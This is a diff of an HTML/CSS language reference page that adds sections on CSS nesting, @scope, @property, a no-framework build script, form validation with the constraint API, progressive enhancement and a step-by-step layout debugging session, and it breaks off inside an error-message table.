@@ -35,10 +35,10 @@
 <section class="wrap page-head">
   <nav class="crumbs"><a href="../languages/">Languages</a> / <span>HTML / CSS</span></nav>
   <h1>HTML / CSS</h1>
-  <p class="muted" style="font-size:14px">16 sections · <code>references/languages/html-css.md</code> · <a href="https://github.com/galeoindus/polyglotarium/blob/main/skills/coding-master/references/languages/html-css.md">edit on GitHub</a></p>
+  <p class="muted" style="font-size:14px">19 sections · <code>references/languages/html-css.md</code> · <a href="https://github.com/galeoindus/polyglotarium/blob/main/skills/coding-master/references/languages/html-css.md">edit on GitHub</a></p>
   <p class="muted" style="font-size:14px;max-width:62ch">Version numbers and tool behaviour change. The sources this page was checked against are listed at the end; re-check anything version-specific against your own toolchain before you rely on it.</p>
 </section>
-<section class="wrap poster-wrap" id="poster"><div class="poster"><div class="poster-cell"><span>Paradigm / type system</span><strong><p>Declarative markup plus a cascade. No type system: every declaration is checked against the property&#x27;s value grammar at parse time and dropped silently if invalid; HTML structure is checked against a content model, not a type</p></strong></div><div class="poster-cell"><span>Runtime or VM</span><strong><p>The browser engine — Blink (Chromium), Gecko (Firefox), WebKit (Safari). No bytecode, no compile step: text is tokenised, parsed and rendered</p></strong></div><div class="poster-cell"><span>Package and build tool</span><strong><p>npm plus Vite; PostCSS or Lightning CSS for transforms; no build step is required to ship a page</p></strong></div><div class="poster-cell"><span>Test runner</span><strong><p>Playwright or WebdriverIO against a real engine; Vitest plus Testing Library for DOM units in jsdom or happy-dom</p></strong></div><div class="poster-cell"><span>Linter</span><strong><p>stylelint (CSS), html-validate (HTML), eslint-plugin-jsx-a11y or axe-core for accessibility</p></strong></div><div class="poster-cell"><span>Formatter</span><strong><p>Prettier — the only widely agreed CSS/HTML formatting, and it is not configurable in the ways people want</p></strong></div><div class="poster-cell"><span>Debugger</span><strong><p>Browser DevTools: Elements, Styles, Computed, Layout, Network, Rendering, Accessibility pane</p></strong></div><div class="poster-cell"><span>Profiler</span><strong><p>DevTools Performance panel with CPU throttling; Lighthouse for a lab score, CrUX for field data</p></strong></div><div class="poster-cell"><span>Standards body</span><strong><p>WHATWG (HTML Living Standard), W3C CSSWG (CSS specs published as numbered modules), W3C WAI (WCAG)</p></strong></div><div class="poster-cell"><span>Release cadence</span><strong><p>Evergreen: Chromium every 4 weeks, Firefox every 4 weeks, Safari roughly every 6-9 weeks tied to an OS release. No version to pin</p></strong></div><div class="poster-cell"><span>Compatibility signal</span><strong><p>Baseline (web-platform-dx) — &quot;newly available&quot; and &quot;widely available&quot; dates per feature; caniuse for engine-level gaps</p></strong></div><div class="poster-cell"><span>Where it is used</span><strong><p>Every web UI, most desktop shells (Electron, Tauri, WebView2), email (a decade-old subset), embedded kiosks, print via the same markup</p></strong></div></div></section>
+<section class="wrap poster-wrap" id="poster"><div class="poster"><div class="poster-cell"><span>Paradigm / type system</span><strong>Declarative markup plus a cascade. No type system: every declaration is checked against the property&#x27;s value grammar at parse time and dropped silently if invalid; HTML structure is checked against a content model, not a type</strong></div><div class="poster-cell"><span>Runtime or VM</span><strong>The browser engine — Blink (Chromium), Gecko (Firefox), WebKit (Safari). No bytecode, no compile step: text is tokenised, parsed and rendered</strong></div><div class="poster-cell"><span>Package and build tool</span><strong>npm plus Vite; PostCSS or Lightning CSS for transforms; no build step is required to ship a page</strong></div><div class="poster-cell"><span>Test runner</span><strong>Playwright or WebdriverIO against a real engine; Vitest plus Testing Library for DOM units in jsdom or happy-dom</strong></div><div class="poster-cell"><span>Linter</span><strong>stylelint (CSS), html-validate (HTML), eslint-plugin-jsx-a11y or axe-core for accessibility</strong></div><div class="poster-cell"><span>Formatter</span><strong>Prettier — the only widely agreed CSS/HTML formatting, and it is not configurable in the ways people want</strong></div><div class="poster-cell"><span>Debugger</span><strong>Browser DevTools: Elements, Styles, Computed, Layout, Network, Rendering, Accessibility pane</strong></div><div class="poster-cell"><span>Profiler</span><strong>DevTools Performance panel with CPU throttling; Lighthouse for a lab score, CrUX for field data</strong></div><div class="poster-cell"><span>Standards body</span><strong>WHATWG (HTML Living Standard), W3C CSSWG (CSS specs published as numbered modules), W3C WAI (WCAG)</strong></div><div class="poster-cell"><span>Release cadence</span><strong>Evergreen: Chromium every 4 weeks, Firefox every 4 weeks, Safari roughly every 6-9 weeks tied to an OS release. No version to pin</strong></div><div class="poster-cell"><span>Compatibility signal</span><strong>Baseline (web-platform-dx) — &quot;newly available&quot; and &quot;widely available&quot; dates per feature; caniuse for engine-level gaps</strong></div><div class="poster-cell"><span>Where it is used</span><strong>Every web UI, most desktop shells (Electron, Tauri, WebView2), email (a decade-old subset), embedded kiosks, print via the same markup</strong></div></div></section>
 <section class="wrap block two-col">
   <div class="doc-body"><h2 id="snapshot">Snapshot</h2>
 <p>CSS has no error channel. An unknown property or an invalid value is dropped during parsing, so a typo deletes one declaration and the page keeps rendering; the only report you get is a stylelint message or a greyed-out line in DevTools. That single design decision explains most CSS debugging: you are never told that two rules disagreed, only that some value won. The cascade decides the winner for every property — origin and importance first, then cascade layer, then specificity, then source order — and it is deterministic, so &quot;the CSS is random&quot; always means &quot;I have not read the cascade order&quot;.</p>
@@ -53,6 +53,38 @@
 <ol><li>Origin and importance: transition declarations, user-agent important, user important, author important, animations, author normal, user normal, user-agent normal.</li><li>Cascade layer, within the same origin and importance band. Later layers win for normal declarations; for <code>!important</code> the order inverts, so the <em>earliest</em> layer wins.</li><li>Specificity per selector as a three-part tuple: ids, then classes/attributes/pseudo-classes, then types/pseudo-elements. <code>:where()</code> contributes zero; <code>:is()</code>, <code>:not()</code> and <code>:has()</code> contribute their most specific argument&#x27;s.</li><li>Source order — the last one wins, which is why a stylesheet&#x27;s import order matters more than its contents.</li></ol>
 <p>Then, per element, inheritance and the <code>initial</code> / <code>inherit</code> / <code>unset</code> / <code>revert</code> / <code>revert-layer</code> keywords resolve anything the cascade did not set directly. <code>revert-layer</code> is the one that matters when you are undoing a reset from inside a later layer.</p>
 <p>Values that need registration: a custom property is an untyped token stream until <code>@property</code> gives it a <code>syntax</code>, an <code>initial-value</code> and <code>inherits</code>. Registration is what makes it animatable and what makes an invalid value fall back to the initial value instead of poisoning every consumer.</p>
+<p>Three additions to the language change how a stylesheet is organised, and all three are in current engines — check Baseline before you build a design system that must last five years on them.</p>
+<p><strong>Nesting.</strong> A rule may contain rules. <code>&amp;</code> refers to the parent selector and is optional in most positions, so the discipline is to write it whenever the meaning is not obvious:</p>
+<pre><code>.card {
+  padding: 1rem;
+
+  .title { margin-block: 0 0.5rem; }            /* .card .title */
+  &amp;.is-open { border-color: oklch(60% 0.2 250); }  /* .card.is-open — &amp; cannot be dropped here */
+  &amp; &gt; .footer { border-block-start: 1px solid; }   /* .card &gt; .footer */
+  &amp;:hover, &amp;:focus-within { outline: 2px solid; }
+
+  @media (width &gt;= 40rem) { display: grid; }     /* at-rules nest too */
+}</code></pre>
+<p>The trap is specificity: nesting resolves like <code>:is(parent)</code>, so a nested rule is <em>at least</em> as specific as its parent. <code>.card { .title { ... } }</code> is (0,2,0), not (0,1,0), and no amount of nesting gets you back down to a single class. Nest two levels deep and you have rebuilt the specificity war you were trying to escape, which is why the rule is one level of nesting for state and children, and <code>@layer</code> for everything structural.</p>
+<p><strong><code>@scope</code></strong> confines a rule set to a subtree, with an optional lower bound:</p>
+<pre><code>@scope (.card) to (.card__body) {
+  img { border-radius: 0.5rem; }        /* only inside .card, but not inside its body */
+}</code></pre>
+<p>Inside a scope, <em>proximity</em> is compared after specificity and before source order, so the rule from the nearest ancestor scope wins. That is the property media queries never had: a component&#x27;s own rules beat a distant parent&#x27;s without <code>!important</code>.</p>
+<p><strong><code>@property</code></strong> registers a custom property with a type, so the engine can validate it, give it a fallback, and interpolate it:</p>
+<pre><code>@property --angle {
+  syntax: &quot;&lt;angle&gt;&quot;;
+  inherits: false;
+  initial-value: 0deg;
+}
+
+.badge {
+  --angle: 0deg;
+  background: conic-gradient(from var(--angle), oklch(70% 0.2 250), oklch(70% 0.2 20));
+  transition: --angle 400ms;
+}
+.badge:hover { --angle: 180deg; }        /* animates only because it is registered */</code></pre>
+<p>Unregistered, <code>--angle</code> is an opaque token stream: it cannot be transitioned, and an invalid value poisons every declaration that consumes it — which is why one broken theme variable blanks half a page.</p>
 <h2 id="project-structure">Project structure</h2>
 <pre><code>my-site/
 ├── index.html            # one &lt;h1&gt;, one &lt;main&gt;, landmarks in document order
@@ -116,8 +148,46 @@ curl -sI http://localhost:4173/ | grep -iE &#x27;content-security-policy|cache-c
 npx playwright open http://localhost:5173
 npx playwright codegen http://localhost:5173    # record a selector-stable test</code></pre>
 <p>Vite is a dev-server and build wrapper, not a requirement: a static site that is four HTML files and one CSS file should be served by any static server and needs none of it. Reach for the bundler when you need hashed filenames for cache busting, a minifier, or a TypeScript/JSX step — not because a tutorial started that way.</p>
+<p>The build, spelled out as scripts rather than as a list of commands someone remembers. This is the no-framework version — Lightning CSS for the stylesheet, esbuild for the module graph, a small Node script for the HTML — and it produces hashed filenames so the cache headers can be <code>immutable</code>:</p>
+<pre><code>{
+  &quot;scripts&quot;: {
+    &quot;clean&quot;: &quot;rm -rf dist&quot;,
+    &quot;css&quot;: &quot;lightningcss --bundle --minify --targets &#x27;&gt;=0.25%, last 2 versions, not dead&#x27; css/app.css -o dist/assets/app.css&quot;,
+    &quot;js&quot;: &quot;esbuild js/main.js --bundle --minify --format=esm --target=es2022 --outdir=dist/assets&quot;,
+    &quot;html&quot;: &quot;node scripts/html.mjs&quot;,
+    &quot;build&quot;: &quot;npm run clean &amp;&amp; npm run css &amp;&amp; npm run js &amp;&amp; npm run html&quot;,
+    &quot;check&quot;: &quot;stylelint \&quot;**/*.css\&quot; &amp;&amp; html-validate \&quot;**/*.html\&quot; &amp;&amp; npm run build &amp;&amp; playwright test&quot;
+  }
+}</code></pre>
+<p><code>--targets</code> is the same browser list stylelint and Playwright should be reading, and it is the only place a browser version belongs. Verify the artefact, not the dev server, because that is the thing users download:</p>
+<pre><code>npm run build
+find dist -type f \( -name &#x27;*.css&#x27; -o -name &#x27;*.js&#x27; \) -exec sh -c \
+  &#x27;printf &quot;%-44s %7s gz\n&quot; &quot;$1&quot; &quot;$(gzip -c &quot;$1&quot; | wc -c)&quot;&#x27; _ {} \;
+curl -sI http://localhost:4173/assets/app.css | grep -i cache-control
+npx playwright test --project=chromium                        # run the suite against dist/</code></pre>
+<p>A realistic budget for a content site: 40 KB gzipped CSS, 60 KB gzipped JavaScript, 150 KB for the hero image, and nothing render-blocking except one stylesheet. Put the numbers in CI as an assertion — <code>test $(gzip -c dist/assets/app.css | wc -c) -lt 40960</code> — because a budget nobody checks is a wish, and print styles, <code>prefers-reduced-motion</code> blocks and <code>@supports</code> fallbacks all land in that same file.</p>
 <h2 id="idioms-that-matter">Idioms that matter</h2>
 <ul><li>Set <code>box-sizing: border-box</code> on <code>*, *::before, *::after</code> first. With <code>content-box</code>, padding and border add to the declared width, so every width you calculate by hand is wrong by the padding.</li><li>Give a flex or grid child <code>min-width: 0</code> (or <code>min-height: 0</code>) when it must shrink. The default <code>min-width: auto</code> refuses to go below the content&#x27;s intrinsic size, so long text overflows instead of wrapping.</li><li>Grid for two dimensions, flex for one, normal flow for prose. Forcing flex onto paragraphs breaks baseline alignment and hyphenation for no gain.</li><li>Use logical properties — <code>margin-inline</code>, <code>padding-block</code>, <code>inset-inline-start</code>, <code>border-start-start-radius</code>. One stylesheet then works in RTL without a second override file.</li><li>Use <code>clamp()</code> for fluid type and spacing instead of a stack of media queries: fewer breakpoints and no gaps between them. <code>font-size: clamp(1rem, 0.9rem + 0.5vw, 1.25rem)</code> is the whole pattern.</li><li>Size by content and cap by maximum: <code>width: 100%; max-width: 60ch</code> survives every viewport; a fixed pixel width does not. <code>ch</code> is the right unit for measure, <code>rem</code> for spacing.</li><li>Keep specificity flat and single-class, and order concerns with <code>@layer</code> (reset, base, layout, components, utilities) instead of escalating selectors.</li><li><code>:where()</code> has zero specificity — use it for resets so anything can override. <code>:is()</code> takes the specificity of its most specific argument, so <code>:is(#a, .b) .c</code> is expensive.</li><li>Use <code>aspect-ratio</code> with <code>object-fit</code> instead of the padding-top percentage hack; it reserves space before the image loads, which is what prevents layout shift.</li><li>Prefer semantic elements — <code>&lt;button&gt;</code>, <code>&lt;label for&gt;</code>, <code>&lt;dialog&gt;</code>, <code>&lt;details&gt;</code> — because keyboard handling, focus management and the accessibility tree come with them. A <code>div</code> with a click handler has none of that and needs three attributes to fake one of them.</li><li><code>:has()</code> lets a parent react to its children: <code>.card:has(img) { padding-block-start: 0 }</code>, <code>form:has(input:invalid) .hint { display: block }</code>. It removes a whole class of JavaScript that used to add a modifier class.</li><li>Container queries replace media queries for components. A card should respond to the width of its container, not of the viewport, because the same card sits in a sidebar and in a full-width hero.</li><li><code>text-wrap: balance</code> on headings (limited to a handful of lines by the engine) and <code>text-wrap: pretty</code> on body copy remove orphan words without touching the markup; <code>color-mix()</code> and <code>oklch()</code> make a palette derivable instead of hand-picked: <code>color-mix(in oklch, var(--brand) 20%, white)</code>.</li><li>Custom properties inherit, are not validated at parse time, and cannot be animated until registered with <code>@property</code>.</li><li>Set <code>scroll-margin-top</code> on anything that is a link target, or a sticky header will cover the heading you just scrolled to.</li></ul>
+<p>Before and after, for the two idioms that pay for themselves immediately.</p>
+<p>A card grid in the float era, which is still in a lot of production CSS:</p>
+<pre><code>/* before: floats, magic percentages, a clearfix, and a breakpoint for every stop */
+.card { float: left; width: 31.5%; margin: 0 2.75% 2.75% 0; }
+.card:nth-child(3n) { margin-right: 0; }
+.row::after { content: &quot;&quot;; display: table; clear: both; }
+@media (max-width: 60rem) { .card { width: 48%; } .card:nth-child(3n) { margin-right: 2.75%; } }
+@media (max-width: 40rem) { .card { width: 100%; margin-right: 0; } }</code></pre>
+<pre><code>/* after: one declaration, correct at every width, no clearfix, no nth-child */
+.grid { display: grid; gap: 1rem; grid-template-columns: repeat(auto-fit, minmax(min(18rem, 100%), 1fr)); }</code></pre>
+<p>The float version fails in four ways the grid version cannot: a fifth card wraps under the wrong column, <code>nth-child</code> fights dynamically inserted cards, the percentages sum to more than 100 on fractional pixels, and a long word in one card sets the width of all of them.</p>
+<p>The same shape appears in the specificity fight, and <code>@layer</code> is the fix rather than a stronger selector:</p>
+<pre><code>/* before: escalation that outlives its author */
+.page--compact .sidebar .card { padding: 0.25rem; }
+.card { padding: 0.75rem !important; }   /* where the file stops being editable */
+
+/* after: order declared once, intent stated once */
+@layer reset, base, layout, components, utilities;
+@layer components { .card { padding: 1rem; } .card--compact { padding: 0.5rem; } }</code></pre>
+<p>A layer order is independent of file order, so a later file adding <code>@layer components</code> cannot beat <code>utilities</code>. The cascade was never the problem; unstated intent was.</p>
 <h2 id="common-tasks-with-code">Common tasks, with code</h2>
 <p>A complete page that is semantic, keyboard-operable and needs no framework:</p>
 <pre><code>&lt;!doctype html&gt;
@@ -227,11 +297,87 @@ test(&#x27;dialog is keyboard-dismissable&#x27;, async ({ page }) =&gt; {
   await page.keyboard.press(&#x27;Escape&#x27;);
   await expect(page.getByRole(&#x27;dialog&#x27;)).toBeHidden();
 });</code></pre>
+<h2 id="forms-validation-and-the-constraint-api">Forms, validation and the constraint API</h2>
+<p>HTML forms are the one place the platform does real work with no JavaScript: a <code>form</code> with <code>action</code> and <code>method</code> submits, validates and navigates on its own. Everything below is about keeping that working while adding polish.</p>
+<p>The constraint validation API is what the browser runs on submit, on <code>input.checkValidity()</code> and on <code>form.reportValidity()</code>: <code>valueMissing</code>, <code>typeMismatch</code>, <code>patternMismatch</code>, <code>tooShort</code>, <code>tooLong</code>, <code>rangeUnderflow</code>, <code>rangeOverflow</code>, <code>stepMismatch</code>, <code>badInput</code>, <code>customError</code>, rolled up into <code>validity.valid</code>. The attributes that drive it are <code>required</code>, <code>type</code>, <code>pattern</code> (implicitly anchored — <code>pattern=&quot;[0-9]{6}&quot;</code> matches the whole value), <code>minlength</code>, <code>maxlength</code>, <code>min</code>, <code>max</code>, <code>step</code> and <code>accept</code>.</p>
+<p>Two behaviours surprise people. <code>:invalid</code> matches immediately on load, so an empty <code>required</code> field is styled as an error before the user has typed anything; <code>:user-invalid</code> only matches after interaction or a submit attempt, and is the selector you want for red borders. And <code>form.submit()</code> bypasses validation entirely — <code>form.requestSubmit()</code> is the one that runs it, fires <code>submit</code>, and honours the submitter button.</p>
+<pre><code>&lt;form id=&quot;signup&quot; action=&quot;/signup&quot; method=&quot;post&quot; novalidate&gt;
+  &lt;fieldset&gt;
+    &lt;legend&gt;Account&lt;/legend&gt;
+
+    &lt;p class=&quot;field&quot;&gt;
+      &lt;label for=&quot;email&quot;&gt;Email&lt;/label&gt;
+      &lt;input id=&quot;email&quot; name=&quot;email&quot; type=&quot;email&quot; autocomplete=&quot;email&quot;
+             required aria-describedby=&quot;email-error&quot;&gt;
+      &lt;span class=&quot;error&quot; id=&quot;email-error&quot; role=&quot;alert&quot;&gt;&lt;/span&gt;
+    &lt;/p&gt;
+
+    &lt;p class=&quot;field&quot;&gt;
+      &lt;label for=&quot;otp&quot;&gt;One-time code&lt;/label&gt;
+      &lt;input id=&quot;otp&quot; name=&quot;otp&quot; inputmode=&quot;numeric&quot; autocomplete=&quot;one-time-code&quot;
+             pattern=&quot;[0-9]{6}&quot; required aria-describedby=&quot;otp-error&quot;&gt;
+      &lt;span class=&quot;error&quot; id=&quot;otp-error&quot; role=&quot;alert&quot;&gt;&lt;/span&gt;
+    &lt;/p&gt;
+  &lt;/fieldset&gt;
+  &lt;button type=&quot;submit&quot;&gt;Create account&lt;/button&gt;
+&lt;/form&gt;</code></pre>
+<pre><code>const form = document.getElementById(&#x27;signup&#x27;);
+
+function messageFor(el) {
+  const v = el.validity;
+  if (v.valueMissing) return &#x27;This field is required.&#x27;;
+  if (v.typeMismatch &amp;&amp; el.type === &#x27;email&#x27;) return &#x27;Use the form name@example.com.&#x27;;
+  if (v.patternMismatch) return el.dataset.patternMessage ?? &#x27;Use the format shown.&#x27;;
+  if (v.tooShort) return `Use at least ${el.minLength} characters.`;
+  return &#x27;Check this value.&#x27;;
+}
+
+function showError(el, message) {
+  const slot = document.getElementById(el.getAttribute(&#x27;aria-describedby&#x27;));
+  slot.textContent = message;
+  el.setAttribute(&#x27;aria-invalid&#x27;, String(Boolean(message)));
+}
+
+form.addEventListener(&#x27;submit&#x27;, (event) =&gt; {
+  event.preventDefault();
+  form.querySelectorAll(&#x27;[aria-describedby]&#x27;).forEach((el) =&gt; showError(el, &#x27;&#x27;));
+
+  if (!form.checkValidity()) {
+    const firstBad = form.querySelector(&#x27;:invalid&#x27;);
+    showError(firstBad, messageFor(firstBad));
+    firstBad.focus();          // move focus to the failure, do not just colour it
+    return;
+  }
+  // FormData covers every named, enabled control — unchecked boxes and disabled
+  // fields are absent, not false, so the server must treat absence as &quot;unset&quot;.
+  fetch(form.action, { method: &#x27;POST&#x27;, body: new FormData(form) });
+});</code></pre>
+<p>The accessibility rules matter more than the styling: error text sits in a node referenced by <code>aria-describedby</code> and carries <code>role=&quot;alert&quot;</code> so it is announced when it appears, focus moves to the first invalid control, <code>aria-invalid</code> is set and cleared, and the label is a real <code>label for</code>, never a placeholder. <code>autocomplete</code> tokens (<code>email</code>, <code>one-time-code</code>, <code>current-password</code>, <code>cc-number</code>, <code>address-line1</code>) are what let a browser or a password manager fill the form correctly, and <code>inputmode</code> picks the keyboard on mobile without changing the input type.</p>
+<p>Never treat client validation as validation. The same rules must exist server-side, because <code>novalidate</code>, a <code>fetch</code> from a script, or curl bypasses everything above. Turn off <code>novalidate</code> only when you have your own error UI — with <code>novalidate</code> absent the browser shows its own bubble, which cannot be styled, is not announced consistently, and disappears on blur.</p>
+<p>Two smaller wins: <code>&lt;fieldset&gt;</code> plus <code>&lt;legend&gt;</code> groups radios so a screen reader announces the group with each option, and <code>step=&quot;any&quot;</code> on a number input whose values are not whole numbers, or the browser rejects <code>1.5</code> with a <code>stepMismatch</code> nobody can explain.</p>
 <h2 id="layout-and-the-cascade-in-practice">Layout and the cascade in practice</h2>
 <p>Which layout mode applies: normal flow for prose; flexbox for one axis with content-sized children (<code>gap</code> works, <code>margin: auto</code> on a child absorbs free space); grid for two axes, overlap, named lines and areas, with <code>subgrid</code> letting a card&#x27;s rows align to its siblings&#x27; rows; absolute positioning for overlays and decoration only; float only for wrapping text around a figure.</p>
 <p>The three classic failures and what the engine is actually doing: a flex child with long content refuses to shrink because <code>min-width: auto</code> resolves to the content&#x27;s min-content size; a <code>height: 100%</code> collapses because the parent&#x27;s height is <code>auto</code> and percentage heights need a definite parent; margins collapse between adjacent blocks (but not inside a flex or grid container, and not across a border or padding) so the visual gap is the larger of the two, not the sum.</p>
 <p>Worth knowing by name: <code>aspect-ratio</code> for media boxes, <code>object-fit: cover</code> instead of background-image hacks, <code>inset: 0</code> for full-bleed overlays, <code>position: sticky</code> with a <code>top</code> value and no <code>overflow: hidden</code> on any ancestor, <code>gap</code> in flexbox, <code>place-items</code>, <code>minmax()</code>, and <code>auto-fit</code> versus <code>auto-fill</code> (<code>auto-fit</code> collapses empty tracks so items stretch; <code>auto-fill</code> keeps them, leaving empty columns).</p>
 <p>Viewport units: <code>svh</code> is the small viewport (browser chrome visible), <code>lvh</code> the large, <code>dvh</code> the dynamic one that changes as chrome animates and therefore re-lays-out during scroll on some engines. <code>100vh</code> on a phone puts content under the address bar; <code>min-height: 100svh</code> is usually the right compromise for a full-screen hero.</p>
+<h2 id="progressive-enhancement-and-browser-support">Progressive enhancement and browser support</h2>
+<p>Nothing in this reference ships to one browser. The decision for each feature is one of four, and making it explicitly is cheaper than discovering it in a bug report from a three-year-old Android WebView.</p>
+<div class="table-wrap"><table class="grid"><thead><tr><th>Feature class</th><th>Strategy</th><th>Why</th></tr></thead><tbody><tr><td>Layout and visual polish (<code>grid</code>, <code>:has()</code>, container queries, <code>oklch()</code>)</td><td>Additive — write the simple fallback first, then override inside <code>@supports</code></td><td>A missing feature degrades to a plainer page, never a broken one</td></tr><tr><td>Behaviour (<code>dialog</code>, <code>details</code>, <code>popover</code>, <code>inert</code>)</td><td>Use the element, add a small polyfill only if the fallback is unusable</td><td>The platform version is better tested than yours</td></tr><tr><td>Syntax-level language features (<code>@layer</code>, <code>@scope</code>, nesting)</td><td>Design around them for old targets, never transpile</td><td>No tool can faithfully downlevel a cascade layer</td></tr><tr><td>JavaScript API</td><td>Polyfill with <code>core-js</code> only if the code path is essential; otherwise feature-detect</td><td>Polyfills cost bytes on every load for a shrinking minority</td></tr></tbody></table></div>
+<p>Feature detection, in the two forms that exist:</p>
+<pre><code>@supports (container-type: inline-size) {
+  .card { container-type: inline-size; }
+  @container (min-width: 30rem) { .card__body { flex-direction: row; } }
+}</code></pre>
+<pre><code>if (&#x27;showModal&#x27; in HTMLDialogElement.prototype) {
+  dialog.showModal();
+} else {
+  location.href = &#x27;/filters&#x27;;           // the no-JS, no-dialog path still works
+}
+if (CSS.supports(&#x27;selector(:has(*))&#x27;)) { document.documentElement.classList.add(&#x27;has-support&#x27;); }</code></pre>
+<p>The browser list is a build input, not an opinion: <code>npx browserslist &quot;defaults, not ie 11&quot;</code> prints the exact versions a target string resolves to, and <code>--coverage</code> gives the audience share it covers. Below 95%, the target is wrong, not the CSS.</p>
+<p>A <code>&lt;script type=&quot;module&quot;&gt;</code> is ignored by every engine that cannot parse it, which is the modern replacement for <code>nomodule</code> gymnastics: ship one module build, and let a <code>&lt;noscript&gt;</code> block or a plain form handle the rest. Content and navigation must work with JavaScript off — not as a moral position but because a failed script tag, an ad blocker and a corporate proxy all produce the same page.</p>
+<p>One thing not to polyfill: features with layout semantics (<code>subgrid</code>, <code>@layer</code>, <code>@scope</code>, container queries) cannot be emulated by a PostCSS plugin — <code>postcss-preset-env</code> rewrites syntax, it does not implement behaviour, so a &quot;polyfilled&quot; cascade layer silently changes which rule wins.</p>
+<p>The honest position: pick one Baseline target, write the fallback for the two or three features that carry layout, and stop reading caniuse tables for <code>gap</code> in flexbox.</p>
 <h2 id="accessibility-basics">Accessibility basics</h2>
 <p>Four things account for most real failures:</p>
 <ol><li>Every control has an accessible name. A <code>&lt;button&gt;</code> with text has one free; an icon-only button needs <code>aria-label=&quot;Close&quot;</code>. An <code>&lt;input&gt;</code> needs <code>&lt;label for=&quot;id&quot;&gt;</code>, a wrapping <code>&lt;label&gt;</code>, or <code>aria-label</code>. A placeholder is not a label — it disappears on input and fails contrast.</li><li>Focus is visible and in a sensible order. Never set <code>outline: none</code> without a replacement. Tab order follows DOM order, so a CSS reorder (<code>order</code>, <code>row-reverse</code>, <code>position: absolute</code>) that disagrees with the DOM produces a keyboard experience nobody can use.</li><li>Meaning is not carried by colour, position or sound alone. An error needs text or an icon as well as red.</li><li>Structure is exposed: one <code>&lt;h1&gt;</code>, headings in order, landmarks so a screen-reader user can jump, <code>&lt;table&gt;</code> with <code>&lt;caption&gt;</code> and <code>scope=&quot;col&quot;</code>, and a correct <code>&lt;html lang&gt;</code> for pronunciation.</li></ol>
@@ -250,6 +396,24 @@ document.documentElement.scrollWidth &gt; document.documentElement.clientWidth; 
 [...document.querySelectorAll(&#x27;[id]&#x27;)].map(el =&gt; el.id)
   .filter((id, i, all) =&gt; all.indexOf(id) !== i);     // duplicate ids</code></pre>
 <p>The tells that identify the usual culprit. The rule is present in Styles but struck through, so a later duplicate or a higher-specificity selector won — the winner is listed above it. The page scrolls sideways but nothing looks wide — an unbroken string, or a flex child with <code>min-width: auto</code>. A <code>z-index</code> has no effect at all — the element is not positioned and not a flex/grid item, so <code>z-index</code> does not apply, or an ancestor created a stacking context with <code>transform</code>, <code>filter</code>, <code>will-change</code> or <code>contain</code>. A style &quot;works in the browser but not on the phone&quot; — a <code>@media</code> query with a range syntax the target engine does not support, or a device toolbar that is not actually emulating the CSS pixel ratio.</p>
+<p>A session, because the sequence is the transferable part. The report: &quot;on an iPhone SE the invoice table scrolls sideways and the page jumps.&quot;</p>
+<ol><li>Reproduce at the reported size before reading code: device toolbar at 375 by 667, or <code>npx playwright screenshot --viewport-size=375,667 http://localhost:5173/invoices.png</code>. Confirm the scrollbar in the built page, not just in dev — the dev server serves unminified CSS and the bug may live in the build.</li><li>Find the element that is actually wider than the viewport, rather than guessing which one it is:</li></ol>
+<pre><code>[...document.querySelectorAll(&#x27;body *&#x27;)]
+  .filter((el) =&gt; el.getBoundingClientRect().right &gt; document.documentElement.clientWidth + 1)
+  .map((el) =&gt; `${el.tagName.toLowerCase()}.${el.className} right=${Math.round(el.getBoundingClientRect().right)}`)
+  .slice(0, 10);
+// [&quot;table.invoice-table right=612&quot;, &quot;div.table-wrap right=612&quot;, ...]</code></pre>
+<p>The outermost offender is usually the container; the innermost is the cause. Here the table is 612 px wide inside a 375 px viewport, and <code>.table-wrap</code> has <code>overflow-x: auto</code> — so the scroll should have been contained, and is not.</p>
+<ol><li>Ask the layout engine why the container is not clipping: select <code>.table-wrap</code>, check the Computed pane for <code>overflow-x</code>. It reads <code>visible</code>. The stylesheet says <code>overflow-x: auto</code>, so something later won. The Styles pane lists both rules and strikes through the loser — a global <code>@layer reset { .table-wrap { overflow: visible } }</code>-style reset, or more often <code>.table-wrap { overflow: visible !important }</code> from a print stylesheet that was never scoped.</li><li>Confirm the cascade, not the file: <code>getComputedStyle($0).overflowX</code> gives <code>visible</code>, and the Styles pane shows the winner with a file and line. That is the whole diagnosis; the rest is a one-line fix — remove the <code>!important</code>, or move the print rules into <code>@media print</code>.</li><li>Check the second symptom separately, because two reports are usually two defects. &quot;The page jumps&quot; is CLS: the Performance panel with &quot;Layout shifts&quot; recorded, or the Rendering drawer&#x27;s Layout Shift Regions overlay, which flashes the shifted area. The shift is the logo image with no <code>width</code>/<code>height</code>, so the header grows by 40 px after the image loads and everything below it moves.</li><li>Fix, then lock it in a test, because the same table will be copied into the next page:</li></ol>
+<pre><code>test(&#x27;invoices table scrolls inside its wrapper, not the page&#x27;, async ({ page }) =&gt; {
+  await page.setViewportSize({ width: 375, height: 667 });
+  await page.goto(&#x27;/invoices&#x27;);
+  const pageOverflow = await page.evaluate(() =&gt;
+    document.documentElement.scrollWidth - document.documentElement.clientWidth);
+  expect(pageOverflow).toBeLessThanOrEqual(1);
+  await expect(page.locator(&#x27;.table-wrap&#x27;)).toHaveCSS(&#x27;overflow-x&#x27;, &#x27;auto&#x27;);
+});</code></pre>
+<p>The transferable parts: reproduce at the reported width in the built artefact, find the offender with a measurement rather than an eye, read the cascade in the Styles pane instead of re-reading the file, and treat each symptom as its own defect until proven otherwise.</p>
 <h2 id="error-decoder">Error decoder</h2>
 <div class="table-wrap"><table class="grid"><thead><tr><th>Message</th><th>What it means</th><th>What to do</th></tr></thead><tbody><tr><td><code>Refused to apply style ... MIME type (&#x27;text/html&#x27;)</code></td><td>The CSS path is wrong and the server returned the 404 page</td><td>Fix the path and the case; check the Network tab for a 404</td></tr><tr><td><code>Uncaught SyntaxError: Unexpected token &#x27;&lt;&#x27;</code></td><td>A <code>&lt;script src&gt;</code> points at HTML, not JS</td><td>Correct the <code>src</code>, or the build output path</td></tr><tr><td><code>Mixed Content: requested an insecure resource</code></td><td>HTTPS page loading <code>http://</code> assets</td><td>Use <code>https://</code> or a protocol-relative path</td></tr><tr><td><code>blocked by CORS policy: No &#x27;Access-Control-Allow-Origin&#x27;</code></td><td>Font, image or module fetched cross-origin without a header</td><td>Serve from the same origin, or add the header server-side</td></tr><tr><td><code>Refused to load ... violates the Content Security Policy</code></td><td>A CSP directive blocks the resource</td><td>Add a nonce or hash, or widen the directive narrowly</td></tr><tr><td><code>[Violation] &#x27;click&#x27; handler took 240ms</code></td><td>A long task blocking the main thread</td><td>Break the work up, or move it to a worker</td></tr><tr><td><code>[DOM] Found 2 elements 